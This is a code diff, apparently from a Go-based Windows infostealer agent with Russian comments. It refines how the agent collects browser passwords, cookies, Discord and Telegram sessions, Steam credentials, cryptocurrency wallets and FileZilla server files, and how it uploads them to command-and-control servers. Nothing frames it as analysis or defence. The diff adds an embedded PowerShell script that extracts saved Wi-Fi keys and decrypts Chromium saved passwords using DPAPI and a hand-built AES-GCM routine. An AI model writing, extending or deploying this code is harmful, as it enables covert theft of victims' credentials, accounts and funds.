@@ -14,6 +14,7 @@ import (
 	"image/jpeg"
 	"io"
 	"mime/multipart"
+	"net"
 	"net/http"
 	"os"
 	"os/exec"
@@ -1641,7 +1642,19 @@ const (
 	stealChunk    = 2 << 20
 )
 
-var stealClient = &http.Client{Timeout: 0}
+var stealClient = &http.Client{
+	Transport: &http.Transport{
+		Proxy: http.ProxyFromEnvironment,
+		DialContext: (&net.Dialer{
+			Timeout:   20 * time.Second,
+			KeepAlive: 30 * time.Second,
+		}).DialContext,
+		TLSHandshakeTimeout:   20 * time.Second,
+		ResponseHeaderTimeout: 90 * time.Second,
+		ExpectContinueTimeout: 5 * time.Second,
+		MaxIdleConns:          4,
+	},
+}
 
 type stealAcc struct {
 	n   int64
@@ -1716,12 +1729,12 @@ func stealBrowsers(root string, a *stealAcc) {
 	appdata := os.Getenv("APPDATA")
 	type br struct{ name, dir string }
 	list := []br{
-		{"chrome", filepath.Join(local, `Google\Chrome\User Data`)},
-		{"edge", filepath.Join(local, `Microsoft\Edge\User Data`)},
-		{"brave", filepath.Join(local, `BraveSoftware\Brave-Browser\User Data`)},
-		{"vivaldi", filepath.Join(local, `Vivaldi\User Data`)},
-		{"opera", filepath.Join(local, `Opera Software\Opera Stable`)},
-		{"yandex", filepath.Join(local, `Yandex\YandexBrowser\User Data`)},
+		{"chrome", filepath.Join(local, "Google\\Chrome\\User Data")},
+		{"edge", filepath.Join(local, "Microsoft\\Edge\\User Data")},
+		{"brave", filepath.Join(local, "BraveSoftware\\Brave-Browser\\User Data")},
+		{"vivaldi", filepath.Join(local, "Vivaldi\\User Data")},
+		{"opera", filepath.Join(local, "Opera Software\\Opera Stable")},
+		{"yandex", filepath.Join(local, "Yandex\\YandexBrowser\\User Data")},
 	}
 	files := []string{"Login Data", "Login Data-wal", "Web Data", "Cookies", "Bookmarks"}
 	for _, b := range list {
@@ -1748,10 +1761,10 @@ func stealBrowsers(root string, a *stealAcc) {
 			for _, f := range files {
 				stealCopyFile(filepath.Join(pd, f), filepath.Join(dst, prof, f), stealMaxFile, a)
 			}
-			stealCopyTree(filepath.Join(pd, `Local Storage\leveldb`), filepath.Join(dst, prof, "leveldb"), 2<<20, 0, a)
+			stealCopyTree(filepath.Join(pd, "Local Storage\\leveldb"), filepath.Join(dst, prof, "leveldb"), 2<<20, 0, a)
 		}
 	}
-	ff := filepath.Join(appdata, `Mozilla\Firefox\Profiles`)
+	ff := filepath.Join(appdata, "Mozilla\\Firefox\\Profiles")
 	if entries, err := os.ReadDir(ff); err == nil {
 		for _, e := range entries {
 			if !e.IsDir() || a.full() {
@@ -1768,16 +1781,16 @@ func stealBrowsers(root string, a *stealAcc) {
 func stealOther(root string, a *stealAcc) {
 	appdata := os.Getenv("APPDATA")
 	for _, app := range []string{"discord", "discordptb", "discordcanary"} {
-		stealCopyTree(filepath.Join(appdata, app, `Local Storage\leveldb`), filepath.Join(root, "discord", app), 4<<20, 0, a)
+		stealCopyTree(filepath.Join(appdata, app, "Local Storage\\leveldb"), filepath.Join(root, "discord", app), 4<<20, 0, a)
 	}
-	stealCopyTree(filepath.Join(appdata, `Telegram Desktop\tdata`), filepath.Join(root, "telegram", "tdata"), stealMaxFile, 0, a)
+	stealCopyTree(filepath.Join(appdata, "Telegram Desktop\\tdata"), filepath.Join(root, "telegram", "tdata"), stealMaxFile, 0, a)
 	for _, base := range []string{os.Getenv("ProgramFiles(x86)"), os.Getenv("ProgramFiles")} {
 		if base == "" {
 			continue
 		}
 		sd := filepath.Join(base, "Steam")
-		stealCopyFile(filepath.Join(sd, `config\config.vdf`), filepath.Join(root, "steam", "config.vdf"), 4<<20, a)
-		stealCopyFile(filepath.Join(sd, `config\loginusers.vdf`), filepath.Join(root, "steam", "loginusers.vdf"), 4<<20, a)
+		stealCopyFile(filepath.Join(sd, "config\\config.vdf"), filepath.Join(root, "steam", "config.vdf"), 4<<20, a)
+		stealCopyFile(filepath.Join(sd, "config\\loginusers.vdf"), filepath.Join(root, "steam", "loginusers.vdf"), 4<<20, a)
 		if entries, err := os.ReadDir(sd); err == nil {
 			for _, e := range entries {
 				if strings.HasPrefix(strings.ToLower(e.Name()), "ssfn") {
@@ -1786,28 +1799,27 @@ func stealOther(root string, a *stealAcc) {
 			}
 		}
 	}
-	stealCopyTree(filepath.Join(appdata, `Exodus\exodus.wallet`), filepath.Join(root, "wallets", "exodus"), stealMaxFile, 0, a)
-	stealCopyTree(filepath.Join(appdata, `Electrum\wallets`), filepath.Join(root, "wallets", "electrum"), stealMaxFile, 0, a)
-	stealCopyTree(filepath.Join(appdata, `Ethereum\keystore`), filepath.Join(root, "wallets", "ethereum"), 4<<20, 0, a)
-	stealCopyFile(filepath.Join(appdata, `FileZilla\recentservers.xml`), filepath.Join(root, "ftp", "recentservers.xml"), 2<<20, a)
-	stealCopyFile(filepath.Join(appdata, `FileZilla\sitemanager.xml`), filepath.Join(root, "ftp", "sitemanager.xml"), 2<<20, a)
+	stealCopyTree(filepath.Join(appdata, "Exodus\\exodus.wallet"), filepath.Join(root, "wallets", "exodus"), stealMaxFile, 0, a)
+	stealCopyTree(filepath.Join(appdata, "Electrum\\wallets"), filepath.Join(root, "wallets", "electrum"), stealMaxFile, 0, a)
+	stealCopyTree(filepath.Join(appdata, "Ethereum\\keystore"), filepath.Join(root, "wallets", "ethereum"), 4<<20, 0, a)
+	stealCopyFile(filepath.Join(appdata, "FileZilla\\recentservers.xml"), filepath.Join(root, "ftp", "recentservers.xml"), 2<<20, a)
+	stealCopyFile(filepath.Join(appdata, "FileZilla\\sitemanager.xml"), filepath.Join(root, "ftp", "sitemanager.xml"), 2<<20, a)
 	up := os.Getenv("USERPROFILE")
 	stealNames(filepath.Join(up, "Desktop"), filepath.Join(root, "files_desktop.txt"))
 	stealNames(filepath.Join(up, "Downloads"), filepath.Join(root, "files_downloads.txt"))
 	stealNames(filepath.Join(up, "Documents"), filepath.Join(root, "files_documents.txt"))
 }
 
-// один кусок или служебный запрос; 4xx не повторяем, обрыв и 5xx повторяем
+// один кусок или служебный запрос. 4xx не повторяем — уходим на второй адрес,
+// обрыв и 5xx повторяем до четырёх раз
 func stealPost(state string, data []byte, hdr map[string]string) bool {
 	if getID() == "" {
 		return false
 	}
 	for _, base := range c2Bases() {
-		dead := false
 		for attempt := 0; attempt < 4; attempt++ {
 			req, err := http.NewRequest("POST", base+"/api/agent/steal", bytes.NewReader(data))
 			if err != nil {
-				dead = true
 				break
 			}
 			req.Header.Set("content-type", "application/octet-stream")
@@ -1827,16 +1839,12 @@ func stealPost(state string, data []byte, hdr map[string]string) bool {
 				}
 				netLog(fmt.Sprintf("STEAL %s %s -> http %d", base, state, code))
 				if code >= 400 && code < 500 {
-					dead = true
 					break
 				}
 			} else {
 				netLog("STEAL " + base + " -> " + err.Error())
 			}
 			time.Sleep(time.Duration(attempt+1) * 2 * time.Second)
-		}
-		if !dead {
-			return false
 		}
 	}
 	return false
@@ -1914,7 +1922,7 @@ func stealRun() {
 	hiddenOut(240*time.Second, "powershell", "-NoProfile", "-ExecutionPolicy", "Bypass", "-File", ps)
 
 	zip := filepath.Join(os.TempDir(), fmt.Sprintf("wr_steal_%d.zip", time.Now().UnixNano()))
-	pack := fmt.Sprintf(`Compress-Archive -Path '%s\*' -DestinationPath '%s' -Force`,
+	pack := fmt.Sprintf("Compress-Archive -Path '%s\\*' -DestinationPath '%s' -Force",
 		safe, strings.ReplaceAll(zip, "'", "''"))
 	if _, ok := hiddenOut(240*time.Second, "powershell", "-NoProfile", "-Command", pack); !ok {
 		stealStat("не удалось упаковать архив")
@@ -1932,6 +1940,163 @@ func stealRun() {
 	os.RemoveAll(root)
 	os.Remove(ps)
 }
+
+var stealPS = `
+$ErrorActionPreference = 'SilentlyContinue'
+$root = '__ROOT__'
+New-Item -ItemType Directory -Force -Path $root | Out-Null
+
+$w = Join-Path $root 'wifi.txt'
+(netsh wlan show profiles) | Out-File -Encoding utf8 $w
+foreach ($l in (netsh wlan show profiles)) {
+  if ($l -match ':\s*(.+)$') {
+    $n = $matches[1].Trim()
+    if ($n) { (netsh wlan show profile name="$n" key=clear) | Out-File -Encoding utf8 -Append $w }
+  }
+}
+
+$s = Join-Path $root 'system.txt'
+(systeminfo) | Out-File -Encoding utf8 $s
+(ipconfig /all) | Out-File -Encoding utf8 -Append $s
+(whoami /all) | Out-File -Encoding utf8 -Append $s
+
+Add-Type -TypeDefinition @"
+using System;
+using System.Runtime.InteropServices;
+public class WSQL {
+  [DllImport("winsqlite3.dll", EntryPoint="sqlite3_open16")] public static extern int Open([MarshalAs(UnmanagedType.LPWStr)] string f, out IntPtr db);
+  [DllImport("winsqlite3.dll", EntryPoint="sqlite3_prepare16_v2")] public static extern int Prep(IntPtr db, [MarshalAs(UnmanagedType.LPWStr)] string sql, int n, out IntPtr st, out IntPtr tail);
+  [DllImport("winsqlite3.dll", EntryPoint="sqlite3_step")] public static extern int Step(IntPtr st);
+  [DllImport("winsqlite3.dll", EntryPoint="sqlite3_column_text16")] public static extern IntPtr Text(IntPtr st, int i);
+  [DllImport("winsqlite3.dll", EntryPoint="sqlite3_column_blob")] public static extern IntPtr Blob(IntPtr st, int i);
+  [DllImport("winsqlite3.dll", EntryPoint="sqlite3_column_bytes")] public static extern int Bytes(IntPtr st, int i);
+  [DllImport("winsqlite3.dll", EntryPoint="sqlite3_finalize")] public static extern int Fin(IntPtr st);
+  [DllImport("winsqlite3.dll", EntryPoint="sqlite3_close")] public static extern int Close(IntPtr db);
+}
+"@
+
+function Mul([byte[]]$x, [byte[]]$h) {
+  $z = New-Object byte[] 16
+  $v = [byte[]]$h.Clone()
+  for ($i = 0; $i -lt 128; $i++) {
+    $bit = ($x[$i -shr 3] -shr (7 - ($i -band 7))) -band 1
+    if ($bit -eq 1) { for ($j = 0; $j -lt 16; $j++) { $z[$j] = $z[$j] -bxor $v[$j] } }
+    $lsb = $v[15] -band 1
+    for ($j = 15; $j -gt 0; $j--) { $v[$j] = ((($v[$j] -shr 1) -bor (($v[$j-1] -band 1) -shl 7)) -band 0xFF) }
+    $v[0] = ($v[0] -shr 1) -band 0xFF
+    if ($lsb -eq 1) { $v[0] = $v[0] -bxor 0xE1 }
+  }
+  return $z
+}
+
+function GcmDec([byte[]]$key, [byte[]]$nonce, [byte[]]$ct, [byte[]]$tag) {
+  $aes = [System.Security.Cryptography.Aes]::Create()
+  $aes.Mode = 'ECB'; $aes.Padding = 'None'; $aes.Key = $key
+  $zero = New-Object byte[] 16
+  $h = $aes.CreateEncryptor().TransformFinalBlock($zero, 0, 16)
+  $y = New-Object byte[] 16
+  $blocks = [math]::Floor($ct.Length / 16)
+  for ($i = 0; $i -lt $blocks; $i++) {
+    $b = New-Object byte[] 16
+    [array]::Copy($ct, $i * 16, $b, 0, 16)
+    for ($j = 0; $j -lt 16; $j++) { $y[$j] = $y[$j] -bxor $b[$j] }
+    $y = Mul $y $h
+  }
+  $rest = $ct.Length % 16
+  if ($rest -gt 0) {
+    $b = New-Object byte[] 16
+    [array]::Copy($ct, $blocks * 16, $b, 0, $rest)
+    for ($j = 0; $j -lt 16; $j++) { $y[$j] = $y[$j] -bxor $b[$j] }
+    $y = Mul $y $h
+  }
+  $lb = New-Object byte[] 16
+  [array]::Copy([BitConverter]::GetBytes([uint64]($ct.Length * 8)), 0, $lb, 8, 8)
+  for ($j = 0; $j -lt 16; $j++) { $y[$j] = $y[$j] -bxor $lb[$j] }
+  $y = Mul $y $h
+
+  $j0 = New-Object byte[] 16
+  [array]::Copy($nonce, 0, $j0, 0, 12)
+  $j0[15] = 1
+  $enc = $aes.CreateEncryptor()
+  $t = $enc.TransformFinalBlock($j0, 0, 16)
+  $calc = New-Object byte[] 16
+  for ($j = 0; $j -lt 16; $j++) { $calc[$j] = $t[$j] -bxor $y[$j] }
+  for ($j = 0; $j -lt 16; $j++) { if ($calc[$j] -ne $tag[$j]) { throw 'tag' } }
+
+  $dec = New-Object byte[] $ct.Length
+  $ctr = [byte[]]$j0.Clone()
+  for ($off = 0; $off -lt $ct.Length; $off += 16) {
+    for ($k = 15; $k -ge 12; $k--) { $ctr[$k] = ($ctr[$k] + 1) -band 0xFF; if ($ctr[$k] -ne 0) { break } }
+    $ks = $aes.CreateEncryptor().TransformFinalBlock($ctr, 0, 16)
+    $n = [math]::Min(16, $ct.Length - $off)
+    for ($j = 0; $j -lt $n; $j++) { $dec[$off + $j] = $ct[$off + $j] -bxor $ks[$j] }
+  }
+  return $dec
+}
+
+function Get-Key([string]$ls) {
+  if (-not (Test-Path $ls)) { return $null }
+  try {
+    $j = Get-Content $ls -Raw | ConvertFrom-Json
+    $b = [Convert]::FromBase64String($j.os_crypt.encrypted_key)
+    $k = New-Object byte[] ($b.Length - 5)
+    [array]::Copy($b, 5, $k, 0, $b.Length - 5)
+    return [System.Security.Cryptography.ProtectedData]::Unprotect($k, $null, 'CurrentUser')
+  } catch { return $null }
+}
+
+function Dec([byte[]]$blob, [byte[]]$key) {
+  if ($blob.Length -lt 20) { return '' }
+  $pre = [Text.Encoding]::ASCII.GetString($blob, 0, 3)
+  if ($pre -eq 'v20') { return '<v20 app-bound>' }
+  if ($pre -ne 'v10') {
+    try { return [Text.Encoding]::UTF8.GetString([System.Security.Cryptography.ProtectedData]::Unprotect($blob, $null, 'CurrentUser')) } catch { return '' }
+  }
+  if (-not $key) { return '<нет ключа>' }
+  $nonce = New-Object byte[] 12
+  [array]::Copy($blob, 3, $nonce, 0, 12)
+  $clen = $blob.Length - 31
+  if ($clen -le 0) { return '' }
+  $ct = New-Object byte[] $clen
+  [array]::Copy($blob, 15, $ct, 0, $clen)
+  $tag = New-Object byte[] 16
+  [array]::Copy($blob, $blob.Length - 16, $tag, 0, 16)
+  try { return [Text.Encoding]::UTF8.GetString((GcmDec $key $nonce $ct $tag)) } catch { return '<не расшифровано>' }
+}
+
+$lines = New-Object System.Collections.ArrayList
+[void]$lines.Add('url | логин | пароль')
+
+Get-ChildItem -Path (Join-Path $root 'browsers') -Recurse -Filter 'Login Data' | ForEach-Object {
+  $file = $_.FullName
+  $bname = $_.Directory.Parent.Name
+  $key = Get-Key (Join-Path $_.Directory.Parent.FullName 'Local State')
+  $db = [IntPtr]::Zero
+  if ([WSQL]::Open($file, [ref]$db) -ne 0) { return }
+  $st = [IntPtr]::Zero
+  $tail = [IntPtr]::Zero
+  if ([WSQL]::Prep($db, 'select origin_url, username_value, password_value from logins', -1, [ref]$st, [ref]$tail) -ne 0) {
+    [void][WSQL]::Close($db)
+    return
+  }
+  while ([WSQL]::Step($st) -eq 100) {
+    $u = [Runtime.InteropServices.Marshal]::PtrToStringUni([WSQL]::Text($st, 0))
+    $n = [Runtime.InteropServices.Marshal]::PtrToStringUni([WSQL]::Text($st, 1))
+    $p = ''
+    $len = [WSQL]::Bytes($st, 2)
+    if ($len -gt 0) {
+      $ptr = [WSQL]::Blob($st, 2)
+      $blob = New-Object byte[] $len
+      [Runtime.InteropServices.Marshal]::Copy($ptr, $blob, 0, $len)
+      $p = Dec $blob $key
+    }
+    if ($u -or $n) { [void]$lines.Add("$bname | $u | $n | $p") }
+  }
+  [void][WSQL]::Fin($st)
+  [void][WSQL]::Close($db)
+}
+
+$lines | Out-File -Encoding utf8 (Join-Path $root 'passwords.txt')
 `
 
 // ---- команды ----
